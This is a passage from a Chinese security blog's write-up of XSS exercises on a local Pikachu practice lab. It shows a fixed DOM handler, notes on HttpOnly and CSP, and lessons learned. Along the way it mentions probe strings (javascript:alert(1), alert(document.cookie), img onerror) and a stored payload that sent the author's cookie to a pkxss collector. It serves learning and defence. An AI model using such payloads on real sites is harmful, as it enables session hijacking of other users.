+<figure class="highlight javascript"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">function</span> <span class="title function_">domxss</span>(<span class="params"></span>)&#123;</span><br><span class="line">    <span class="keyword">var</span> str = <span class="variable language_">document</span>.<span class="title function_">getElementById</span>(<span class="string">&quot;text&quot;</span>).<span class="property">value</span>;</span><br><span class="line">    <span class="keyword">if</span> (!<span class="regexp">/^https?:\/\//i</span>.<span class="title function_">test</span>(str)) &#123;   <span class="comment">// 只放行 http/https</span></span><br><span class="line">        <span class="keyword">return</span>;</span><br><span class="line">    &#125;</span><br><span class="line">    <span class="keyword">var</span> a = <span class="variable language_">document</span>.<span class="title function_">createElement</span>(<span class="string">&quot;a&quot;</span>);</span><br><span class="line">    a.<span class="property">href</span> = str;              <span class="comment">// 值只是属性，不是 HTML</span></span><br><span class="line">    a.<span class="property">textContent</span> = <span class="string">&quot;what do you see?&quot;</span>;</span><br><span class="line">    <span class="keyword">var</span> box = <span class="variable language_">document</span>.<span class="title function_">getElementById</span>(<span class="string">&quot;dom&quot;</span>);</span><br><span class="line">    box.<span class="property">innerHTML</span> = <span class="string">&quot;&quot;</span>;</span><br><span class="line">    box.<span class="title function_">appendChild</span>(a);</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+
+<p>两道锁：<code>createElement</code> 加 <code>textContent</code> 保证内容不被当代码解析；正则保证 <code>href</code> 里不会出现 <code>javascript:</code> 这种伪协议——不用标签也能执行，<code>javascript:alert(1)</code> 一样弹。</p>
+<p>还有两道纵深防御，单独提一下：</p>
+<ul>
+<li><strong>HttpOnly</strong>：给 <code>PHPSESSID</code> 加上这个标记，<code>document.cookie</code> 直接返回空，cookie 偷不走。但注意它挡不住”以你的身份发请求”，因为浏览器发请求时照样自动带 cookie，只是 JS 读不到而已</li>
+<li><strong>CSP</strong>：限制页面能加载哪些来源的脚本，能挡住外链脚本和一部分内联脚本。但它对 <code>innerHTML</code> 里的 <code>&lt;img onerror&gt;</code> 这类事件属性不一定管用，别以为配了 CSP 就安全了</li>
+</ul>
+<hr>
+<h2 id="九、我踩的坑"><a href="#九、我踩的坑" class="headerlink" title="九、我踩的坑"></a>九、我踩的坑</h2><p><strong>存储型提交完看到”两条留言”，以为重复提交了。</strong> 其实一条是测试用的 <code>1</code>，另一条是 payload 本身——<code>&lt;script&gt;</code> 不显示，所以正文是空的。空的那条才是要的。</p>
+<p><strong>后台报”数据库连接失败”，我一直在检查账号密码。</strong> 实际是 <code>pkxss</code> 库没建，配置一个字都没错。这个报错文案太容易把人带偏。</p>
+<p><strong>修好库之后记录还是空的。</strong> 因为之前那次请求在 <code>cookie.php</code> 里被 <code>exit</code> 掉了，得回留言板刷新一次重新触发。</p>
+<p><strong>DOM 那关顺手点了链接。</strong> 结果跳到 404，反而成了最好的解释——404 的地址栏就是”我的输入变成了 URL”的直接证据。</p>
+<p><strong><code>alert(document.cookie)</code> 在输入框里看着像没输全。</strong> 框太窄，光标在末尾，只看得见尾巴。别以为是自己打错了。</p>
+<hr>
+<h2 id="收尾"><a href="#收尾" class="headerlink" title="收尾"></a>收尾</h2><p>Pikachu 不判定通关。我的判据还是那句：做出了本来不该发生的事——页面执行了我写的代码、后台收到了我的 cookie、地址栏里出现了我拼的路径。</p>
+<p>三个弹窗（get、post、DOM）证明的是”能执行”；存储型那条记录证明的是”能拿走别人的身份”。后者才是这门课要考的点。</p>
+<p>XSS 模块还剩一个盲打，场景是先留言、等管理员登录后台触发，需要在后台找自己的 payload。原理和存储型一样，只是触发点看不见、要等。等有整块时间再打。</p>
+<p>十三张过程截图在 <code>images/</code> 目录，按模块命名（<code>refl-get-*</code>、<code>refl-post-*</code>、<code>stored-*</code>、<code>dom-*</code>）。</p>
+</article><div class="post-copyright"><div class="post-copyright__author"><span class="post-copyright-meta"><i class="fas fa-circle-user fa-fw"></i>文章作者: </span><span class="post-copyright-info"><a href="https://waterwater-blue.github.io">waterwater-blue</a></span></div><div class="post-copyright__type"><span class="post-copyright-meta"><i class="fas fa-square-arrow-up-right fa-fw"></i>文章链接: </span><span class="post-copyright-info"><a href="https://waterwater-blue.github.io/2026/12/05/pikachu-xss-writeup/">https://waterwater-blue.github.io/2026/12/05/pikachu-xss-writeup/</a></span></div><div class="post-copyright__notice"><span class="post-copyright-meta"><i class="fas fa-circle-exclamation fa-fw"></i>版权声明: </span><span class="post-copyright-info">本博客所有文章除特别声明外，均采用 <a href="https://creativecommons.org/licenses/by-nc-sa/4.0/" target="_blank">CC BY-NC-SA 4.0</a> 许可协议。转载请注明来源 <a href="https://waterwater-blue.github.io" target="_blank">waterwater-blue</a>！</span></div></div><div class="tag_share"><div class="post-meta__tag-list"><a class="post-meta__tags" href="/tags/%E7%BD%91%E7%BB%9C%E5%AE%89%E5%85%A8/">网络安全</a><a class="post-meta__tags" href="/tags/%E6%B8%97%E9%80%8F%E6%B5%8B%E8%AF%95/">渗透测试</a><a class="post-meta__tags" href="/tags/Pikachu/">Pikachu</a><a class="post-meta__tags" href="/tags/XSS/">XSS</a></div><div class="post-share"><div class="social-share" data-image="/img/butterfly-icon.png" data-sites="facebook,x,wechat,weibo,qq"></div><link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/butterfly-extsrc@1.1.6/sharejs/dist/css/share.min.css" media="print" onload="this.media='all'"><script src="https://cdn.jsdelivr.net/npm/butterfly-extsrc@1.1.6/sharejs/dist/js/social-share.min.js" defer></script></div></div><nav class="pagination-post" id="pagination"><a class="pagination-related full-width" href="/2026/12/05/pikachu-sqli-writeup/" title="Pikachu 靶场 SQL 注入六关记录：单引号、恒真条件与 where 劫持"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-right"><div class="info-1"><div class="info-item-1">下一篇</div><div class="info-item-2">Pikachu 靶场 SQL 注入六关记录：单引号、恒真条件与 where 劫持</div></div><div class="info-2"><div class="info-item-1">环境是本地 phpstudy 搭的 Pikachu，入口 http://127.0.0.1/pikachu。数据库里 member 表有 7 个用户（vince、allen、kobe、grady、kevin、lucy、lili），密码统一 123456，正好拿来当”1 条 vs 7 条”的对照组。 这篇记录按我实际打的顺序写，六关分别是字符型、数字型、搜索型、xx 型、insert&#x2F;update 和 delete。中间踩的坑比 payload 本身更有意思，放在最后单说。  一、字符型注入：先让页面报错第一关我选字符型而不是数字型，因为它是 GET，地址栏改一个字就能打，不用抓包。 正常输入 vince，页面回一行： 12your uid:1your email is: vince@pikachu.com  然后我把输入换成一个单引号：  页面直接变成一句英文： 12You have an error in your SQL syntax; check the manual that correspondsto your MySQL server version for...</div></div></div></a></nav><div class="relatedPosts"><div class="headline"><i class="fas fa-thumbs-up fa-fw"></i><span>相关推荐</span></div><div class="relatedPosts-list"><a class="pagination-related" href="/2026/12/05/pikachu-sqli-writeup/" title="Pikachu 靶场 SQL 注入六关记录：单引号、恒真条件与 where 劫持"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2026-12-05</div><div class="info-item-2">Pikachu 靶场 SQL 注入六关记录：单引号、恒真条件与 where 劫持</div></div><div class="info-2"><div class="info-item-1">环境是本地 phpstudy 搭的 Pikachu，入口 http://127.0.0.1/pikachu。数据库里 member 表有 7 个用户（vince、allen、kobe、grady、kevin、lucy、lili），密码统一 123456，正好拿来当”1 条 vs 7 条”的对照组。 这篇记录按我实际打的顺序写，六关分别是字符型、数字型、搜索型、xx 型、insert&#x2F;update 和 delete。中间踩的坑比 payload 本身更有意思，放在最后单说。  一、字符型注入：先让页面报错第一关我选字符型而不是数字型，因为它是 GET，地址栏改一个字就能打，不用抓包。 正常输入 vince，页面回一行： 12your uid:1your email is: vince@pikachu.com  然后我把输入换成一个单引号：  页面直接变成一句英文： 12You have an error in your SQL syntax; check the manual that correspondsto your MySQL server version for...</div></div></div></a><a class="pagination-related" href="/2026/11/01/smile-vuln-cve-2011-2523/" title="笑脸漏洞（CVE-2011-2523）检测 PoC"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2026-11-01</div><div class="info-item-2">笑脸漏洞（CVE-2011-2523）检测 PoC</div></div><div class="info-2"><div class="info-item-1"> 漏洞编号：CVE-2011-2523漏洞名称：vsftpd 2.3.4 供应链后门（俗称”笑脸漏洞”）实验平台：VMware Workstation + Kali Linux 2026.2（攻击机）+ Metasploitable2（靶机）PoC 语言：Python 3  一、漏洞概述1.1 事件背景2011 年 6 月 30 日至 7 月 3 日，vsftpd（Very Secure FTP Daemon）的官方下载站点 vsftpd.beasts.org 被入侵。攻击者将官网提供的 vsftpd-2.3.4.tar.gz 源码包替换为植入了恶意后门的版本，在 str.c 与 sysdeputil.c 两个源文件中插入了额外的代码。 任何在此期间下载并自行编译安装该源码包的用户，其 FTP 服务均会在运行时开启一个无需认证即可获取 root 权限的 bind shell。该事件由安全研究员 Chris Evans 于 2011 年 7 月率先发现并公开，随后被 assigned 漏洞编号 CVE-2011-2523。 由于触发该后门需要在 FTP 登录用户名中包含形似笑脸的字...</div></div></div></a><a class="pagination-related" href="/2026/09/28/dengbao-2-notes/" title="对等保2.0的理解"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2026-09-28</div><div class="info-item-2">对等保2.0的理解</div></div><div class="info-2"><div class="info-item-1">网络安全等级保护制度是我国网络安全领域的基本制度。通过学习《网络安全法》及等级保护2.0系列标准，我对其出台背景、标准体系、核心要求和实践意义形成了如下认识。 一、等保2.0的出台背景与法律依据等级保护制度在我国已有十余年实践。2007年《信息安全等级保护管理办法》（公通字〔2007〕43号）发布，标志着等级保护1.0正式启动，确立了定级备案、建设整改、等级测评和监督检查四项”规定动作”，并以《信息系统安全等级保护基本要求》（GB&#x2F;T 22239-2008）为核心形成标准体系。 随着云计算、移动互联、物联网、工业控制和大数据等新技术新应用快速发展，传统以狭义信息系统为对象的保护模式已难以覆盖新风险。2017年6月《中华人民共和国网络安全法》正式施行，其第二十一条明确规定”国家实行网络安全等级保护制度”，第三十一条进一步规定对关键信息基础设施在等级保护基础上实行重点保护。法律的实施为等级保护制度赋予了新的内涵，也推动标准体系从1.0升级为2.0。 等保2.0并非对1.0的否定，而是在继承”分级保护、分等级施策”核心思想基础上的全面升级：保护对象更广、技术与管理要求更全、主...</div></div></div></a><a class="pagination-related" href="/2026/10/18/qq-wireshark-analysis/" title="用 Wireshark 抓取自己的 QQ 流量：它到底走 TCP 还是 UDP？加密了吗？能还原出明文文件吗？"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2026-10-18</div><div class="info-item-2">用 Wireshark 抓取自己的 QQ 流量：它到底走 TCP 还是 UDP？加密了吗？能还原出明文文件吗？</div></div><div class="info-2"><div class="info-item-1">抓包是网络分析的入门功夫。装好 Wireshark，双击网卡，点击”开始”，看着屏幕上滚动的数据包，很多人会有一种”我能看见互联网了”的错觉。 但真正有意思的问题不是”我看到了什么”，而是三个追问：  QQ 到底用 UDP 还是 TCP？ 它的通信是加密还是明文？ 如果是明文，能不能把传输的文件原样捞出来？  网上关于第一个问题的答案两极分化。有人信誓旦旦”QQ 用 UDP 8000 端口”，也有人说是 TCP。到底谁对？ 我用自己的电脑和手机做了两组抓包，尝试回答这三个问题。结论是：第一个问题的流传版本已经过时，第二个答案是”加密”，第三个问题的答案取决于一个容易被忽略的前提。  隐私声明：本文所有抓包均基于本人自有账号、本人设备，在本人局域网内完成。文中 IP、域名等可能定位到个人网络的信息已做脱敏处理，未包含任何聊天内容、账号信息或第三方通信数据。  一、实验环境与方法   项目 配置    操作系统 Windows 11   抓包工具 Wireshark 4.x   PC 端 QQ NTQQ 9.9.x   手机端 QQ 8.9.x   网络环境 校园网（WLAN）   ...</div></div></div></a></div></div></div><div class="aside-content" id="aside-content"><div class="card-widget card-info text-center"><div class="avatar-img"><img src="/img/butterfly-icon.png" onerror="this.onerror=null;this.src='/img/friend_404.gif'" alt="avatar"/></div><div class="author-info-name">waterwater-blue</div><div class="author-info-description">waterwater-blue 的个人博客</div><div class="site-data"><a href="/archives/"><div class="headline">文章</div><div class="length-num">7</div></a><a href="/tags/"><div class="headline">标签</div><div class="length-num">14</div></a><a href="/categories/"><div class="headline">分类</div><div class="length-num">3</div></a></div><a id="card-info-btn" target="_blank" rel="noopener" href="https://github.com/xxxxxx"><i class="fab fa-github"></i><span>Follow Me</span></a><div class="card-info-social-icons"><a class="social-icon" href="https://github.com/waterwater-blue" target="_blank" title="Github"><i class="fab fa-github" style="color: #24292e;"></i></a></div></div><div class="card-widget card-announcement"><div class="item-headline"><i class="fas fa-bullhorn fa-shake"></i><span>公告</span></div><div class="announcement_content">This is my Blog</div></div><div class="sticky_layout"><div class="card-widget" id="card-toc"><div class="item-headline"><i class="fas fa-stream"></i><span>目录</span><span class="toc-percentage"></span></div><div class="toc-content"><ol class="toc"><li class="toc-item toc-level-2"><a class="toc-link" href="#%E4%B8%80%E3%80%81%E5%8F%8D%E5%B0%84%E5%9E%8B-XSS%EF%BC%88get%EF%BC%89%EF%BC%9A%E5%85%88%E6%90%9E%E6%B8%85%E6%A5%9A%E8%BE%93%E5%85%A5%E5%8E%BB%E4%BA%86%E5%93%AA%E5%84%BF"><span class="toc-number">1.</span> <span class="toc-text">一、反射型 XSS（get）：先搞清楚输入去了哪儿</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E4%BA%8C%E3%80%81%E5%8F%8D%E5%B0%84%E5%9E%8B-XSS%EF%BC%88post%EF%BC%89%EF%BC%9A%E5%90%8C%E4%B8%80%E4%B8%AA%E6%B4%9E%EF%BC%8C%E6%8D%A2%E4%B8%AA%E5%85%A5%E5%8F%A3"><span class="toc-number">2.</span> <span class="toc-text">二、反射型 XSS（post）：同一个洞，换个入口</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E4%B8%89%E3%80%81%E6%8A%8A-alert-%E6%8D%A2%E6%88%90%E7%9C%9F%E4%B8%9C%E8%A5%BF"><span class="toc-number">3.</span> <span class="toc-text">三、把 alert 换成真东西</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E5%9B%9B%E3%80%81%E5%AD%98%E5%82%A8%E5%9E%8B-XSS%EF%BC%9A%E4%B8%80%E6%9D%A1%E7%95%99%E8%A8%80%EF%BC%8C%E7%AD%89%E7%9D%80%E6%89%80%E6%9C%89%E4%BA%BA"><span class="toc-number">4.</span> <span class="toc-text">四、存储型 XSS：一条留言，等着所有人</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E4%BA%94%E3%80%81%E4%B8%AD%E9%97%B4%E5%9D%8F%E6%8E%89%E7%9A%84%E9%82%A3%E4%B8%AA%E5%90%8E%E5%8F%B0"><span class="toc-number">5.</span> <span class="toc-text">五、中间坏掉的那个后台</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E5%85%AD%E3%80%81DOM-%E5%9E%8B-XSS%EF%BC%9A%E6%9C%8D%E5%8A%A1%E5%99%A8%E5%85%A8%E7%A8%8B%E6%B2%A1%E7%9C%8B%E8%A7%81"><span class="toc-number">6.</span> <span class="toc-text">六、DOM 型 XSS：服务器全程没看见</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E4%B8%83%E3%80%81%E4%B8%89%E7%A7%8D%E6%94%BE%E4%B8%80%E8%B5%B7%E7%9C%8B"><span class="toc-number">7.</span> <span class="toc-text">七、三种放一起看</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E5%85%AB%E3%80%81%E6%80%8E%E4%B9%88%E4%BF%AE"><span class="toc-number">8.</span> <span class="toc-text">八、怎么修</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E4%B9%9D%E3%80%81%E6%88%91%E8%B8%A9%E7%9A%84%E5%9D%91"><span class="toc-number">9.</span> <span class="toc-text">九、我踩的坑</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E6%94%B6%E5%B0%BE"><span class="toc-number">10.</span> <span class="toc-text">收尾</span></a></li></ol></div></div><div class="card-widget card-recent-post"><div class="item-headline"><i class="fas fa-history"></i><span>最新文章</span></div><div class="aside-list"><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2026/12/05/pikachu-xss-writeup/" title="Pikachu 靶场 XSS 三关：从弹窗到把 cookie 偷走">Pikachu 靶场 XSS 三关：从弹窗到把 cookie 偷走</a><time datetime="2026-12-05T10:00:00.000Z" title="发表于 2026-12-05 18:00:00">2026-12-05</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2026/12/05/pikachu-sqli-writeup/" title="Pikachu 靶场 SQL 注入六关记录：单引号、恒真条件与 where 劫持">Pikachu 靶场 SQL 注入六关记录：单引号、恒真条件与 where 劫持</a><time datetime="2026-12-05T08:10:00.000Z" title="发表于 2026-12-05 16:10:00">2026-12-05</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2026/12/03/kali-apache-web-server/" title="把一台 Kali 虚拟机变成 Web 服务器：从打开 SSH 到换掉默认页">把一台 Kali 虚拟机变成 Web 服务器：从打开 SSH 到换掉默认页</a><time datetime="2026-12-03T10:20:00.000Z" title="发表于 2026-12-03 18:20:00">2026-12-03</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2026/11/01/smile-vuln-cve-2011-2523/" title="笑脸漏洞（CVE-2011-2523）检测 PoC">笑脸漏洞（CVE-2011-2523）检测 PoC</a><time datetime="2026-11-01T06:30:00.000Z" title="发表于 2026-11-01 14:30:00">2026-11-01</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2026/10/18/qq-wireshark-analysis/" title="用 Wireshark 抓取自己的 QQ 流量：它到底走 TCP 还是 UDP？加密了吗？能还原出明文文件吗？">用 Wireshark 抓取自己的 QQ 流量：它到底走 TCP 还是 UDP？加密了吗？能还原出明文文件吗？</a><time datetime="2026-10-18T11:40:00.000Z" title="发表于 2026-10-18 19:40:00">2026-10-18</time></div></div></div></div></div></div></main><footer id="footer"><div class="footer-other"><div class="footer-copyright"><span class="copyright">&copy;&nbsp;2026 By waterwater-blue</span><span class="framework-info"><span>框架 </span><a target="_blank" rel="noopener" href="https://hexo.io">Hexo 8.1.2</a><span class="footer-separator">|</span><span>主题 </span><a target="_blank" rel="noopener" href="https://github.com/jerryc127/hexo-theme-butterfly">Butterfly 5.7.0</a></span></div></div></footer></div><div id="rightside"><div id="rightside-config-hide"><button id="readmode" type="button" title="阅读模式"><i class="fas fa-book-open"></i></button><button id="darkmode" type="button" title="日间和夜间模式切换"><i class="fas fa-adjust"></i></button><button id="hide-aside-btn" type="button" title="单栏和双栏切换"><i class="fas fa-arrows-alt-h"></i></button></div><div id="rightside-config-show"><button id="rightside-config" type="button" title="设置"><i class="fas fa-cog fa-spin"></i></button><button class="close" id="mobile-toc-button" type="button" title="目录"><i class="fas fa-list-ul"></i></button><button id="go-up" type="button" title="回到顶部"><span class="scroll-percent"></span><i class="fas fa-arrow-up"></i></button></div></div><div><script src="/js/utils.js?v=5.7.0"></script><script src="/js/main.js?v=5.7.0"></script><div class="js-pjax"></div><script async data-pjax src="//busuanzi.ibruce.info/busuanzi/2.3/busuanzi.pure.mini.js"></script></div></body></html>
